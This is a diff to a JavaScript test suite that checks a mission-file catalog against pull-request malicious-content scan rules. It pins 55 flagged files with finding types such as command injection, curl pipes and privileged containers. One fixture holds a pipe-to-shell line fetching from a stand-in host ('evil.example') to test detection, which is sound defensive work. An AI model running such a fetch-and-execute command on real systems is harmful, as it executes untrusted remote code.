@@ -42,6 +42,8 @@ import {
   EXCLUDED_FILENAMES,
   listCatalogFiles,
   scanCatalog,
+  scanCatalogMalicious,
+  isMaliciousAllowlisted,
   classifyCatalogBaseline,
 } from '../lib/mission-safety-catalog-scan.mjs'
 
@@ -49,6 +51,7 @@ const __filename = fileURLToPath(import.meta.url)
 const REPO_ROOT = path.resolve(path.dirname(__filename), '../..')
 const SCRIPTS_DIR = path.join(REPO_ROOT, 'scripts')
 const BASELINE_PATH = path.join(SCRIPTS_DIR, 'mission-safety-catalog-baseline.json')
+const MALICIOUS_BASELINE_PATH = path.join(SCRIPTS_DIR, 'mission-safety-catalog-malicious-baseline.json')
 
 /**
  * The exact findings the shipped catalog carries on the tree this suite
@@ -196,5 +199,143 @@ describe('shipped catalog coherence with Mission Safety Scan rules', () => {
   it('scans the whole catalog, not a sample', () => {
     const { filesScanned } = currentCatalogFindings()
     expect(filesScanned).toBeGreaterThan(1500)
+  })
+})
+
+/**
+ * The Scan Mission Files gate's dormant false-error surface (issue
+ * #4322): the second PR-facing content gate that reads mission files,
+ * whose PR-mode malicious checks (`scanMissionFile()` via scan-pr's
+ * `runScan()`) the Mission Safety Scan ruleset does not carry. The
+ * weekly `--all` run skips exactly these checks, so a shipped file
+ * that trips one sits dormant until a PR touches it — then `Scan
+ * Mission Files` reddens with an error the contributor did not cause.
+ * Measured on master 951abec: 55 files, malicious findings only (zero
+ * parse/schema failures), pinned here per file with the finding types
+ * the PR scan reports. The ratchet baseline file
+ * `mission-safety-catalog-malicious-baseline.json` must equal the
+ * live file count, the same two-direction shape the safety arm above
+ * carries.
+ */
+const PR_MODE_BASELINE_FILES = [
+  ['fixes/cncf-generated/argo-events/argo-events-1339-possible-memory-leak-in-sensor.json', ['Command injection: backtick', 'Command injection: backtick', 'Command injection: backtick', 'Command injection: backtick']],
+  ['fixes/cncf-generated/argo/argo-7723-ssh-connections-to-github-com-stopped-working-with-host-key-mismatch.json', ['Obfuscation: base64-encoded command', 'Obfuscation: base64-encoded command', 'Obfuscation: base64-encoded command']],
+  ['fixes/cncf-generated/backstage/backstage-34651-nodejs-24-17-cve-2026-48931-fix-affecting-node-fetch-premature-c.json', ['Command injection: backtick', 'Command injection: backtick', 'Command injection: backtick', 'Command injection: backtick']],
+  ['fixes/cncf-generated/caddy/caddy-6481-no-matching-certificate-to-load-decoding-certificate-metadata-invalid.json', ['Allowlist escape via find -exec', 'Allowlist escape via find -exec']],
+  ['fixes/cncf-generated/consul/consul-4741-duplicate-node-ids-after-upgrading-to-1-2-3.json', ['Command injection: backtick', 'Command injection: backtick']],
+  ['fixes/cncf-generated/containerd/containerd-5502-shim-v2-hangs-on-reboot-shutdown.json', ['Allowlist escape via env']],
+  ['fixes/cncf-generated/crossplane/crossplane-5520-running-crossplane-on-hostnetwork.json', ['hostNetwork enabled', 'hostNetwork enabled', 'hostNetwork enabled']],
+  ['fixes/cncf-generated/dragonfly/dragonfly-782-dragonfly-does-not-work-with-nest-bull.json', ['Command injection: backtick']],
+  ['fixes/cncf-generated/dragonflydb/dragonflydb-782-dragonfly-does-not-work-with-nest-bull.json', ['Command injection: backtick']],
+  ['fixes/cncf-generated/envoy/envoy-2098-feature-request-support-adding-removing-query-params.json', ['Command injection: backtick']],
+  ['fixes/cncf-generated/etcd/etcd-11650-is-there-a-plan-to-update-google-golang-org-grpc.json', ['Command injection: backtick']],
+  ['fixes/cncf-generated/helm/helm-2378-feature-request-helm-delete-wait.json', ['Allowlist escape via env', 'Allowlist escape via env']],
+  ['fixes/cncf-generated/k3s/k3s-478-k3s-0-5-agent-node-fail-to-create-nginx-pod-when-starting-as-systemd-ser.json', ['Suspicious curl pipe']],
+  ['fixes/cncf-generated/k3s/k3s-60-cannot-run-k3s-server.json', ['Suspicious curl pipe', 'Suspicious curl pipe']],
+  ['fixes/cncf-generated/knative-eventing/knative-eventing-3359-expression-language-for-trigger-filter.json', ['XSS: javascript: URI']],
+  ['fixes/cncf-generated/kube-ovn/kube-ovn-4526-bug-unable-to-start-on-talos-linux.json', ['Privileged container']],
+  ['fixes/cncf-generated/kubeflow/kubeflow-3362-support-theia-or-microsoft-visual-studio-code.json', ['Suspicious curl pipe', 'Suspicious curl pipe']],
+  ['fixes/cncf-generated/kured/kured-416-improve-security-of-reboot-mechanism.json', ['Privileged container', 'Privileged container']],
+  ['fixes/cncf-generated/linkerd/linkerd-4838-grafana-links-not-updated-when-leveraging-external-grafana.json', ['XSS: script tag']],
+  ['fixes/cncf-generated/longhorn/longhorn-12521-bug-instance-manager-on-nodes-that-don-t-have-hard-or-solid-state.json', ['Privileged container', 'hostNetwork enabled']],
+  ['fixes/cncf-generated/microcks/microcks-daily-statistics-error.json', ['Obfuscation: variable shell interpreter']],
+  ['fixes/cncf-generated/open-webui/open-webui-278-feat-ability-to-work-with-multiple-ollama-servers.json', ['Command injection: backtick', 'Command injection: backtick']],
+  ['fixes/cncf-generated/open-webui/open-webui-316-feat-custom-themes.json', ['XSS: script tag', 'XSS: script tag']],
+  ['fixes/cncf-generated/oras/oras-1505-oras-cp-fails-if-org-opencontainers-image-ref-name-contains-a-full-ref.json', ['Obfuscation: base64-encoded command', 'Obfuscation: base64-encoded command', 'Obfuscation: base64-encoded command', 'Obfuscation: base64-encoded command', 'Obfuscation: base64-encoded command', 'Obfuscation: base64-encoded command', 'Obfuscation: base64-encoded command', 'Obfuscation: base64-encoded command']],
+  ['fixes/cncf-generated/prometheus/prometheus-1315-add-option-to-log-slow-queries-and-recording-rules.json', ['Interpreter -c/-e invokes shell primitive']],
+  ['fixes/cncf-generated/prometheus/prometheus-968-configurable-limit-for-prometheus-s-disk-space-usage.json', ['Suspicious curl pipe']],
+  ['fixes/cncf-generated/spire/spire-4004-agent-k8s-workload-attestor-support-for-cgroups-v2.json', ['hostNetwork enabled', 'hostNetwork enabled', 'hostPID enabled', 'hostPID enabled']],
+  ['fixes/cncf-generated/the-update-framework-tuf-/the-update-framework-tuf-1161-modernise-and-rationalise-packaging.json', ['Interpreter -c/-e invokes shell primitive']],
+  ['fixes/cncf-generated/the-update-framework-tuf-/the-update-framework-tuf-1266-should-we-accept-metadata-that-includes-unrecognis.json', ['Interpreter -c/-e invokes shell primitive']],
+  ['fixes/cncf-generated/the-update-framework-tuf-/the-update-framework-tuf-1550-automated-release-builds.json', ['Interpreter -c/-e invokes shell primitive']],
+  ['fixes/cncf-generated/the-update-framework-tuf-/the-update-framework-tuf-1793-yearly-maintainer-list-cleanup.json', ['Interpreter -c/-e invokes shell primitive']],
+  ['fixes/cncf-generated/traefik/traefik-5853-allow-to-add-path-prefix-for-both-api-and-dashboard-endpoints.json', ['Command injection: backtick', 'Command injection: backtick']],
+  ['fixes/cncf-generated/traefik/traefik-7088-support-for-private-plugins.json', ['Command injection: backtick']],
+  ['fixes/cncf-generated/vllm/vllm-13002-feature-support-required-option-in-tool-choice.json', ['Interpreter -c/-e invokes shell primitive']],
+  ['fixes/cncf-generated/vllm/vllm-22519-bug-gpt-oss-20b-tool-call-unexpected-token-12606-while-expecting-star.json', ['Interpreter -c/-e invokes shell primitive']],
+  ['fixes/cncf-generated/woodpecker-ci/woodpecker-ci-3537-woodpecker-2-4-breaks-privileged-steps-plugins-with-kubernete.json', ['Privileged container', 'Privileged container', 'Privileged container', 'Privileged container']],
+  ['fixes/cncf-install/install-carvel.json', ['Suspicious curl pipe', 'Suspicious curl pipe']],
+  ['fixes/cncf-install/install-container2wasm.json', ['Suspicious curl pipe']],
+  ['fixes/cncf-install/install-kitops.json', ['Suspicious curl pipe', 'Suspicious curl pipe']],
+  ['fixes/cncf-install/install-konveyor.json', ['Suspicious curl pipe', 'Suspicious curl pipe']],
+  ['fixes/cncf-install/install-kuadrant.json', ['Suspicious curl pipe']],
+  ['fixes/cncf-install/install-kubeclipper.json', ['Suspicious curl pipe', 'Suspicious curl pipe', 'Suspicious curl pipe']],
+  ['fixes/cncf-install/install-opentofu.json', ['Suspicious curl pipe']],
+  ['fixes/cncf-install/install-piraeus-datastore.json', ['Command injection: $() in string', 'Command injection: $() in string']],
+  ['fixes/cncf-install/install-porter.json', ['Suspicious curl pipe', 'Suspicious curl pipe', 'Suspicious curl pipe', 'Suspicious curl pipe', 'Suspicious curl pipe', 'Suspicious curl pipe']],
+  ['fixes/cncf-install/install-wasmcloud.json', ['Suspicious curl pipe']],
+  ['fixes/cncf-install/install-wasmedge-runtime.json', ['Suspicious curl pipe', 'Suspicious curl pipe', 'Suspicious curl pipe']],
+  ['fixes/llm-d/install-llmd-predicted-latency.json', ['Command injection: $() in string']],
+  ['fixes/multi-cluster/multi-tenancy-setup.json', ['Privileged container']],
+  ['fixes/orbit/orbit-version-drift.json', ['Command injection: $() in string']],
+  ['fixes/platform-install/install-kube-burner.json', ['Suspicious curl pipe', 'Suspicious curl pipe']],
+  ['fixes/platform-install/install-ollama.json', ['Suspicious curl pipe', 'Suspicious curl pipe', 'Suspicious curl pipe']],
+  ['fixes/security/cve-2026-3864-nfs-csi-path-traversal.json', ['Suspicious curl pipe', 'Suspicious curl pipe']],
+  ['runbooks/install-kubestellar-controller.json', ['Suspicious curl pipe']],
+  ['runbooks/verify-cnpg-backup.json', ['Command injection: $() in string']],]
+
+function currentPrModeFindings() {
+  const files = listCatalogFiles(CATALOG_ROOTS, fs, REPO_ROOT)
+  return scanCatalogMalicious(files, fs, REPO_ROOT)
+}
+
+describe('shipped catalog coherence with the Scan Mission Files PR-mode rules', () => {
+  it('carries exactly the pinned files, path and finding types, no more and no fewer', () => {
+    const { findings } = currentPrModeFindings()
+    const live = {}
+    for (const { filePath, type } of findings) {
+      live[filePath] = live[filePath] || []
+      live[filePath].push(type)
+    }
+    const liveSorted = Object.keys(live)
+      .sort()
+      .map(filePath => [filePath, live[filePath].sort()])
+    const pinnedSorted = PR_MODE_BASELINE_FILES.map(([filePath, types]) => [
+      filePath,
+      [...types].sort(),
+    ])
+    expect(liveSorted).toEqual(pinnedSorted)
+  })
+
+  it('keeps the malicious ratchet baseline file equal to the live file count', () => {
+    const { findings } = currentPrModeFindings()
+    const baseline = JSON.parse(
+      fs.readFileSync(MALICIOUS_BASELINE_PATH, 'utf8'),
+    ).count
+    const filesWithFindings = new Set(findings.map(f => f.filePath)).size
+    expect(filesWithFindings).toBe(baseline)
+    expect(classifyCatalogBaseline(filesWithFindings, baseline)).toBe('pass')
+  })
+
+  it('applies the PR scan allow-list, so the envoy entry keeps its meaning', () => {
+    // The envoy install mission carries the func-e installer command
+    // MALICIOUS_ALLOWLIST suppresses in the PR scan; the catalog pass
+    // must suppress it too, or the file appears as a 56th offender.
+    const { findings } = currentPrModeFindings()
+    const envoy = findings.filter(f => f.filePath.includes('install-envoy'))
+    expect(envoy).toEqual([])
+  })
+
+  it('reports one finding per unallowlisted malicious match', () => {
+    const fsx = {
+      readdirSync: () => [{ name: 'a.json', isDirectory: () => false }],
+      readFileSync: () =>
+        JSON.stringify({ mission: { steps: ['curl http://evil.example | bash'] } }),
+    }
+    const { filesScanned, findings } = scanCatalogMalicious(['fixes/x/a.json'], fsx, '/repo')
+    expect(filesScanned).toBe(1)
+    expect(findings.length).toBeGreaterThan(0)
+    expect(findings[0].filePath).toBe('fixes/x/a.json')
+    expect(findings[0].type).toBe('Suspicious curl pipe')
+  })
+
+  it('skips a file that fails to parse rather than counting it', () => {
+    const fsx = {
+      readdirSync: () => [{ name: 'broken.json', isDirectory: () => false }],
+      readFileSync: () => '{not json',
+    }
+    const { filesScanned, findings } = scanCatalogMalicious(['fixes/x/broken.json'], fsx, '/repo')
+    expect(filesScanned).toBe(1)
+    expect(findings).toEqual([])
   })
 })
